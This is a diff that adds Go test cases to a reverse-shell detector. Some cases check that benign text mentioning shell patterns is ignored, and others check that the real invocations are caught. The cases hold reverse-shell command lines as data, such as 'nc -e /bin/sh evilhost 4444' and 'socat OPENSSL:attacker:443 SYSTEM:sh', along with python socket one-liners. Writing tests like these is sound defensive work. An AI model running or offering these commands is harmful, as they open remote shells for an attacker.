@@ -280,6 +280,28 @@ func TestDetectReverseShells(t *testing.T) {
 			},
 			wantCount: 5,
 		},
+		// Strong patterns in another program's arguments are text: a search
+		// pattern, a commit message, an agent prompt.
+		{name: "grep for bash -i", processes: []Process{{PID: 1, User: "1000", Command: `grep -rn bash -i .`}}, wantCount: 0},
+		{name: "rg for socket.socket", processes: []Process{{PID: 1, User: "1000", Command: `rg -n socket.socket src/`}}, wantCount: 0},
+		{name: "grep for fsockopen and System.Net.Sockets", processes: []Process{{PID: 1, User: "1000", Command: `grep -rnE fsockopen|System.Net.Sockets docs/`}}, wantCount: 0},
+		{name: "commit message with reverse-shell commands", processes: []Process{{PID: 1, User: "1000", Command: `git commit -m detect bash -i, nc -e /bin/sh 10.0.0.1 4444 and socat tcp:10.0.0.1:4444 exec:sh`, Name: "git"}}, wantCount: 0},
+		{name: "agent prompt with reverse-shell commands", processes: []Process{{PID: 1, User: "1000", Command: `claude -p explain why perl -MIO -e and ruby -rsocket count as bash -i over tcp`, Name: "claude"}}, wantCount: 0},
+		{name: "agent shell wrapper running grep for bash -i", processes: []Process{{PID: 1, User: "1000", Command: `/bin/bash -c -l source /tmp/snap.sh && eval 'grep -rn "bash -i" .' < /dev/null && pwd -P >| /tmp/cwd`, Name: "bash"}}, wantCount: 0},
+		{name: "shell wrapper committing a message with nc -e", processes: []Process{{PID: 1, User: "1000", Command: `bash -lc git commit -m "flag nc -e and socket.socket"`, Name: "bash"}}, wantCount: 0},
+		{name: "python script given a pattern argument", processes: []Process{{PID: 1, User: "1000", Command: `python3 tools/scan.py --pattern socket.socket`, Name: "python3"}}, wantCount: 0},
+		// The real forms still fire, also inside a shell payload or with an
+		// argv[0] that doesn't name the program.
+		{name: "interactive bash in a shell payload", processes: []Process{{PID: 1, User: "1000", Command: `bash -c nohup bash -i >& /dev/null &`, Name: "bash"}}, wantCount: 1},
+		{name: "nc -e in a shell payload", processes: []Process{{PID: 1, User: "1000", Command: `sh -c exec nc -e /bin/sh evilhost 4444`, Name: "sh"}}, wantCount: 1},
+		{name: "python reverse shell in an eval'd payload", processes: []Process{{PID: 1, User: "1000", Command: `bash -c eval 'python3 -c "import pty,socket;s=socket.socket()"'`, Name: "bash"}}, wantCount: 1},
+		{name: "env-wrapped socat in a shell payload", processes: []Process{{PID: 1, User: "1000", Command: `sh -c X=1 env -i socat OPENSSL:attacker:443 SYSTEM:sh`, Name: "sh"}}, wantCount: 1},
+		{name: "python -c after an option with a value", processes: []Process{{PID: 1, User: "1000", Command: `python3 -W ignore -c import socket;s=socket.socket()`, Name: "python3"}}, wantCount: 1},
+		{name: "interactive shell with a spoofed argv[0]", processes: []Process{{PID: 1, User: "1000", Command: `worker -i`, Name: "bash"}}, wantCount: 1},
+		{name: "python with a spoofed argv[0]", processes: []Process{{PID: 1, User: "1000", Command: `worker -c import socket;s=socket.socket()`, Name: "python3"}}, wantCount: 1},
+		{name: "nc -e in a bash -lc payload", processes: []Process{{PID: 1, User: "1000", Command: `bash -lc nc -e /bin/sh evilhost 4444`, Name: "bash"}}, wantCount: 1},
+		{name: "nc -e after a shell -o option", processes: []Process{{PID: 1, User: "1000", Command: `bash -o pipefail -c nc -e /bin/sh evilhost 4444`, Name: "bash"}}, wantCount: 1},
+		{name: "deeply nested shell payloads", processes: []Process{{PID: 1, User: "1000", Command: `sh -c eval eval eval eval eval 'echo bash -i'`, Name: "sh"}}, wantCount: 1},
 		{
 			name: "powershell TCP reverse shell stays detected",
 			processes: []Process{
